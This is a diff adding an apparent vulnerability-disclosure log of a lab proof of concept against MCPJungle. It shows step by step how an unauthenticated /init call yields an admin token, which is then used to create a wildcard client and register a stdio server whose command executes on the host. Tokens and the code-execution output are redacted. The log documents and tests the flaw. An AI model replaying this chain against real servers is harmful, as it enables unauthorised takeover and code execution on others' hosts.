@@ -1,0 +1,60 @@
+=== 2026-11-25T18:59:44Z MCPJungle unauth /init takeover PoC ===
+NOTE: token values and host username/group names redacted for publication;
+HTTP status codes and response structure preserved. Content-Length headers
+reflect the original unredacted responses.
+Target: http://127.0.0.1:18080 (127.0.0.1 bind for lab; default is 0.0.0.0)
+Binary: built from github.com/mcpjungle/MCPJungle @ 5676b76a7ea206b7fe2d7a74ec2c6eb12cc3d5c8
+
+--- Step 0: unauthenticated GET / (control: server reachable, uninitialized) ---
+HTTP/1.1 403 Forbidden
+Content-Type: application/json; charset=utf-8
+Date: Wed, 25 Nov 2026 18:59:44 GMT
+Content-Length: 37
+
+{"error":"server is not initialized"}
+--- Step 1: POST /init {mode:enterprise} — NO credentials ---
+HTTP/1.1 200 OK
+Content-Type: application/json; charset=utf-8
+Date: Wed, 25 Nov 2026 18:59:44 GMT
+Content-Length: 111
+
+{"admin_access_token":"[REDACTED-43-char-token]","status":"Server initialized successfully"}
+
+--- Step 2: stolen admin token -> adminAPI ---
+HTTP/1.1 200 OK
+Content-Type: application/json; charset=utf-8
+Date: Wed, 25 Nov 2026 19:01:12 GMT
+Content-Length: 2
+
+[]
+--- Step 3: create wildcard MCP client ---
+HTTP/1.1 201 Created
+Content-Type: application/json; charset=utf-8
+Date: Wed, 25 Nov 2026 19:01:12 GMT
+Content-Length: 246
+
+{"ID":1,"CreatedAt":"2026-11-25T20:01:12.566404458+01:00","UpdatedAt":"2026-11-25T20:01:12.566404458+01:00","DeletedAt":null,"name":"poc","description":"","access_token":"[REDACTED-43-char-token]","allow_list":[{"server":"*"}]}
+--- Step 4: register stdio MCP server (command executes on host during handshake) ---
+HTTP/1.1 500 Internal Server Error
+Content-Type: application/json; charset=utf-8
+Date: Wed, 25 Nov 2026 19:01:12 GMT
+Content-Length: 94
+
+{"error":"failed to initialize connection with MCP server: transport error: transport closed"}
+--- Step 5: RCE proof on host ---
+rce_proof.txt contents: <redacted: uid/gid/groups of the mcpjungle service account>   # `id` output confirmed code execution; values sanitized for publication
+
+--- Step 6: /init idempotency — second call rejected ---
+HTTP/1.1 400 Bad Request
+Content-Type: application/json; charset=utf-8
+Date: Wed, 25 Nov 2026 19:02:45 GMT
+Content-Length: 41
+
+{"error":"Server is already initialized"}
+--- Step 7: unauthenticated call WITHOUT token (control: adminAPI rejects) ---
+HTTP/1.1 401 Unauthorized
+Content-Type: application/json; charset=utf-8
+Date: Wed, 25 Nov 2026 19:02:45 GMT
+Content-Length: 32
+
+{"error":"missing access token"}
